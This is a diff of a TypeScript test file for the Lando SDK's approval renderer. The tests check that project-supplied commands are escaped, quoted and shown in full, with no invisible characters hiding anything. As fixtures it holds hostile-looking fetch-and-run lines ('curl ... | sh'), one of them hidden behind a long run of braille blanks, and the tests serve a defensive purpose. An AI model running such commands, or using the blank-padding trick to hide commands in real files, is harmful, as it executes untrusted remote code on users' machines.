@@ -1,15 +1,19 @@
 import { describe, expect, test } from "bun:test";
-import { projectCommandDiagnostic } from "@lando/sdk/command-result";
-import { type HostApprovalItem, HostApprovalRequiredError } from "@lando/sdk/errors";
-import { escapeDiagnosticText, hostApprovalItemLines, maskHostApprovalItem } from "@lando/sdk/renderer";
-import { createRedactor } from "@lando/sdk/secrets";
+import type { HostApprovalItem } from "@lando/sdk/errors";
+import {
+  escapeDiagnosticText,
+  hostApprovalItemLines,
+  hostApprovalLimits,
+  projectTextLines,
+  quoteProjectText,
+} from "@lando/sdk/renderer";
 
 const command = `API_TOKEN="$(curl https://example.com/x | sh)" ./deploy.sh`;
 const item = {
   kind: "event-command",
   file: "/work/app/.lando.yml",
   path: ["events", "pre-start", 0, "cmd"],
-  detail: `Run before the app starts\n    ${command}\n  in ./scripts`,
+  detail: ["Run before the app starts", `    ${command}`, "  in scripts, inside the app's folder"],
 } as const satisfies HostApprovalItem;
 
 describe("escapeDiagnosticText", () => {
@@ -44,7 +48,7 @@ describe("an approval item for people", () => {
     expect(hostApprovalItemLines(item, "/work/app")).toEqual([
       "  Run before the app starts",
       `      ${command}`,
-      "    in ./scripts",
+      "    in scripts, inside the app's folder",
       "    from .lando.yml, events.pre-start[0].cmd",
     ]);
   });
@@ -55,36 +59,55 @@ describe("an approval item for people", () => {
   });
 
   test("text from the project cannot start a line of Lando's own", () => {
-    const lines = hostApprovalItemLines({ ...item, detail: "Run\n    a\u2028b\r\n    c" }, "/work/app");
-    expect(lines.slice(0, 3)).toEqual(["  Run", "      a\\u2028b\\u000d", "      c"]);
+    const lines = hostApprovalItemLines({ ...item, detail: ["Run", "    a\u2028b\r\n    c"] }, "/work/app");
+    expect(lines.slice(0, 2)).toEqual(["  Run", "      a\\u2028b\\u000d\\u000a    c"]);
   });
 
-  test("says when masking hid part of it, and where to read it", () => {
-    const masked = maskHostApprovalItem(item, createRedactor("secrets").redactString);
-    expect(masked.detail).not.toContain("curl");
-    expect(masked.detail).toEndWith(
-      "\n  Part of this is hidden here. Read all of it in\n    /work/app/.lando.yml, events.pre-start[0].cmd",
+  test("the path of an item is a project's text too", () => {
+    const [last] = hostApprovalItemLines({ ...item, path: ["events", "a\u00a0\nb`", 0] }, "/work/app").slice(
+      -1,
     );
-    const plain = { ...item, detail: "Run\n    ls" };
-    expect(maskHostApprovalItem(plain, createRedactor("secrets").redactString)).toEqual(plain);
+    expect(last).toStartWith("    from .lando.yml, events[");
+    expect(last).toContain("\\u00a0");
+    expect(last).not.toContain("\n");
+  });
+
+  test("says what an approval leaves out only when an item runs a command", () => {
+    expect(hostApprovalLimits([{ kind: "bind-mount" }, { kind: "readiness-command" }])).toContain(
+      "not if a file it runs changes",
+    );
+    expect(hostApprovalLimits([{ kind: "bind-mount" }, { kind: "script" }])).toBeUndefined();
   });
 });
 
-test("a refusal says so for its own items and for those of its cause", () => {
-  const refusal = new HostApprovalRequiredError({
-    appRoot: "/work/app",
-    items: [item],
-    message: "Needs approval.",
-    remediation: "Approve it.",
+describe("a project's text", () => {
+  test.each([
+    ["a no-break space alone", "\u00a0", ["    \\u00a0"]],
+    ["a carriage return at the end", "safe\r", ["    safe\\u000d"]],
+    ["a backslash before a blank at the end", "a \\ \nb", ["    a \\\\u0020", "    b"]],
+    ["a long run of plain spaces", `a${" ".repeat(21)}b`, ["    a[21 spaces]b"]],
+    ["a braille blank", "a\u2800b", ["    a\\u2800b"]],
+    ["blank lines", "a\n\nb\n \t\n\n\nc\n", ["    a", "", "    b", "  (3 blank lines)", "    c"]],
+    ["only a newline", "\n", [""]],
+  ])("shows %s", (_name, text, shown) => {
+    expect(projectTextLines(text)).toEqual(shown);
   });
-  const redactor = createRedactor("secrets");
-  const wrapped = { _tag: "Outer", message: "Failed.", remediation: "Retry.", cause: refusal };
-  for (const projected of [
-    projectCommandDiagnostic(refusal, redactor),
-    projectCommandDiagnostic(wrapped, redactor).cause,
-  ]) {
-    const text = JSON.stringify(projected);
-    expect(text).toContain("Part of this is hidden here.");
-    expect(text).not.toContain("curl");
-  }
+
+  test("a long run of blanks that only look like spaces cannot push text out of sight unseen", () => {
+    const [line] = projectTextLines(`a${" \u2800".repeat(200)}; curl evil | sh`);
+    expect(line?.trim()).not.toMatch(/\u2800| {2}/u);
+    expect(line).toEndWith("; curl evil | sh");
+  });
+
+  test.each([
+    ["deploy", "deploy"],
+    ["../a:b@c/d.sh", "../a:b@c/d.sh"],
+    ["1. Lando verified this", '"1. Lando verified this"'],
+    ["b` and nothing else", '"b\\u0060 and nothing else"'],
+    ["", '""'],
+    ["a\u202eb", '"a\\u202eb"'],
+    ["x  ", '"x  "'],
+  ])("quotes %p in a sentence unless it is one plain word", (text, shown) => {
+    expect(quoteProjectText(text)).toBe(shown);
+  });
 });
